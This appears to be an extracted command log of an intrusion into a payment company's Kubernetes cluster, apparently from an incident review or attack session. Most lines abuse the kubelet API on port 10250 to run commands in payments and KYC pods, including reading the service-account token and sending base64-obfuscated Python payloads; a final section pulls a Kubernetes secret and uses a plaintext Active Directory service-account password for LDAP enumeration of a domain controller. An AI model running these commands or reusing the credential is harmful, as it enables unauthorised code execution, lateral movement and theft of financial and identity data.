+2026-12-06T20:24:54.807Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=id -o /tmp/rz | L 1769907
+2026-12-06T20:25:08.447Z | curl -sk -m 20 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943135-dck9n/settle?cmd=id -o /tmp/s1 | L 1769719
+2026-12-06T20:25:40.571Z | curl -sk -m 60 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=TOK%3D%24%28cat%20%2Fvar%2Frun%2Fsecrets%2Fkubernetes.io%2Fserviceaccount%2Ftoken%29%3B%20curl%20-sk%20-m%2015%20-H%20%22A | L 1769477
+2026-12-06T20:25:49.157Z | curl -sk -m 60 -XPOST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LHNzbCxqc29uCmN0eD1zc2wuX2Ny | L 1769338
+2026-12-06T20:25:53.432Z | curl -sk -m 60 -XPOST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc-docs?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LHNzbCxqc29uLGJhc2U2NApjdHg9c3Ns | L 1769289
+2026-12-06T20:25:57.298Z | curl -sk -m 60 -XPOST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHVybGxpYi5yZXF1ZXN0LHNzbCxqc29uLGJhc2U2NApjdHg9c3NsLl9jc | L 1769222
+2026-12-06T21:15:00.959Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451952
+2026-12-06T21:15:01.145Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451916
+2026-12-06T21:15:01.281Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451880
+2026-12-06T21:15:01.409Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451844
+2026-12-06T21:15:01.516Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451808
+2026-12-06T21:15:01.572Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451772
+2026-12-06T21:15:03.165Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451710
+2026-12-06T21:15:03.221Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451674
+2026-12-06T21:15:03.276Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451638
+2026-12-06T21:15:03.332Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451602
+2026-12-06T21:15:03.389Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451566
+2026-12-06T21:15:03.478Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451530
+2026-12-06T21:15:03.529Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451494
+2026-12-06T21:15:03.590Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451458
+2026-12-06T21:15:03.644Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451422
+2026-12-06T21:15:03.713Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451386
+2026-12-06T21:15:03.764Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451350
+2026-12-06T21:15:03.815Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451314
+2026-12-06T21:15:03.865Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451278
+2026-12-06T21:15:03.929Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451242
+2026-12-06T21:15:03.993Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451206
+2026-12-06T21:15:04.042Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451170
+2026-12-06T21:15:04.091Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451134
+2026-12-06T21:15:04.138Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451098
+2026-12-06T21:15:04.206Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451062
+2026-12-06T21:15:04.269Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 451026
+2026-12-06T21:15:04.322Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450990
+2026-12-06T21:15:04.384Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450954
+2026-12-06T21:15:04.456Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450918
+2026-12-06T21:15:04.509Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450882
+2026-12-06T21:15:04.557Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450846
+2026-12-06T21:15:04.618Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450810
+2026-12-06T21:15:04.711Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450774
+2026-12-06T21:15:04.783Z | curl -sk -m 8 -XPOST https://10.10.3.11:10250/run/payments/settlement-engine-29943195-sbjl9/settle?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IGdsb2IsYmFzZTY0LHN5cwpvPW9wZW4oJy9wcm9jLzE | L 450738
+2026-12-06T21:19:05.455Z | curl -sk -m10 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id | L 341278
+2026-12-06T21:19:38.743Z | curl -sk -m10 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=hostname | L 326476
+2026-12-06T21:19:38.789Z | curl -sk -m10 -X POST https://10.10.3.11:10250/run/kyc/wrongpod/kyc?cmd=hostname | L 326458
+2026-12-06T21:19:49.484Z | curl -sk -m20 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=cat%20/etc/hostname%3B%20echo%20---%3B%20ls%20/srv%3B%20echo%20---%3B%20ls%20/srv/kyc%20%7C%20head%20-3%3B%20echo%20---%3B%20ls%20/ | L 321670
+2026-12-06T21:19:55.439Z | curl -sk -m20 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20%22cat%20/etc/hostname%3B%20echo%20---%3B%20ls%20/srv%3B%20echo%20---%3B%20ls%20/srv/kyc%20%7C%20head%20-3%3B%20echo%20-- | L 319030
+2026-12-06T21:20:12.228Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2NhdCAvZXRjL | L 316969
+2026-12-06T21:20:17.070Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2N1cmwgLXN2I | L 316957
+2026-12-06T21:20:19.711Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2NhdCAvYXBwL | L 316879
+2026-12-06T21:21:56.914Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2VjaG8gaGk7I | L 316202
+2026-12-06T21:22:08.445Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2ltcG9ydCB1c | L 316184
+2026-12-06T21:22:18.077Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3ByaW50KDErM | L 316094
+2026-12-06T21:22:18.454Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3ByaW50KF9fa | L 316082
+2026-12-06T21:22:25.741Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3B5dGhvbjMgL | L 316070
+2026-12-06T21:22:26.131Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3doaWNoIHB5d | L 316058
+2026-12-06T21:22:26.529Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2xzIC91c3IvY | L 316046
+2026-12-06T21:22:31.064Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3B5dGhvbjMgL | L 316034
+2026-12-06T21:22:31.448Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2VjaG8gb25lO | L 316022
+2026-12-06T21:22:31.842Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ2VjaG8gaGVsb | L 316010
+2026-12-06T21:22:37.382Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20%22exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oJ3ByaW50KD | L 315998
+2026-12-06T21:22:43.725Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20%22exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob2 | L 315986
+2026-12-06T21:22:53.836Z | curl -sk -m20 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20%22print%282%29%22 -w \n[%{http_code}]\n | L 315902
+2026-12-06T21:23:00.355Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20%27print%282%29%27 -w \n[%{http_code}]\n | L 315872
+2026-12-06T21:23:00.714Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20print%282%29 -w \n[%{http_code}]\n | L 315842
+2026-12-06T21:23:01.086Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20%2Dc%20%27print%283%29%27 -w \n[%{http_code}]\n | L 315812
+2026-12-06T21:23:11.954Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=echo%20%22A%20B%22 -w \n[%{http_code}]\n | L 315776
+2026-12-06T21:23:12.311Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=sh%20-c%20%22echo%20X%22 -w \n[%{http_code}]\n | L 315740
+2026-12-06T21:23:12.653Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20%27import%20sys%3Bprint(7)%27 -w \n[%{http_code}]\n | L 315722
+2026-12-06T21:23:13.013Z | curl -sk -m15 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=printf%20%27%25s%5Cn%27%20ZZ -w \n[%{http_code}]\n | L 315692
+2026-12-06T21:23:20.611Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315602
+2026-12-06T21:23:37.068Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315590
+2026-12-06T21:23:41.190Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315578
+2026-12-06T21:23:43.416Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315566
+2026-12-06T21:23:43.812Z | curl -sk -m30 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315542
+2026-12-06T21:23:52.186Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315428
+2026-12-06T21:23:55.225Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315380
+2026-12-06T21:24:01.356Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315356
+2026-12-06T21:24:09.410Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315344
+2026-12-06T21:24:22.480Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315215
+2026-12-06T21:24:27.740Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315167
+2026-12-06T21:24:30.946Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315155
+2026-12-06T21:24:35.268Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315143
+2026-12-06T21:24:45.801Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315131
+2026-12-06T21:25:03.413Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315027
+2026-12-06T21:25:03.874Z | curl -sk -m30 -X POST https://10.10.3.11:10250/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydweXRob24zJ | L 315009
+2026-12-06T21:26:14.297Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydw | L 313999
+2026-12-06T21:26:18.236Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydw | L 313921
+2026-12-06T21:26:20.967Z | curl -sk -m60 -X POST https://10.10.3.11:10250/run/payments/mizanpay-api-7869655dbf-k5hvh/api?cmd=python3%20-c%20exec%28__import__%28%27base64%27%29.b64decode%28%27aW1wb3J0IHN1YnByb2Nlc3Msc3lzCnI9c3VicHJvY2Vzcy5ydW4oWydw | L 313909
+count: 313
+
+=====  settlement-ad / svc_settle refs  =====
+2026-12-06T19:14:57.401Z | kubectl --kubeconfig /opt/mizan-deploy/kubeconfig -n payments get secret settlement-ad -o yaml | L 2249745
+2026-12-06T19:18:56.759Z | kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret settlement-ad -n payments -o jsonpath={.data} | L 2130862
+2026-12-06T19:19:01.939Z | kubectl --kubeconfig /opt/mizan-deploy/kubeconfig get secret settlement-ad -n payments -o jsonpath={.data} | L 2130396
+2026-12-06T19:22:41.845Z | python3 /tmp/ld.py 10.10.1.10  (objectClass=*) defaultNamingContext,dnsHostName 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2116882
+2026-12-06T19:23:01.112Z | python3 /tmp/ld.py 10.10.1.10:636  (objectClass=*) defaultNamingContext,dnsHostName 0 MIZAN\svc_settle o3WJkSxBUQ1O6GA1G2HRBO7SAa1! | L 2115700
+2026-12-06T19:23:14.773Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=svc_settle) sAMAccountName,cn,description,userPrincipalName,memberOf,distinguishedName,adminCount,userAccountControl,servicePrincipalName,las | L 2115010
+2026-12-06T19:23:21.437Z | python3 /tmp/ld.py 10.10.1.10:636 DC=corp,DC=mizanchain,DC=com (sAMAccountName=r.cruz) sAMAccountName,cn,description,userPrincipalName,memberOf,distinguishedName,adminCount,userAccountControl 2 MIZAN\svc_settle o3WJkSxBU | L 2114710
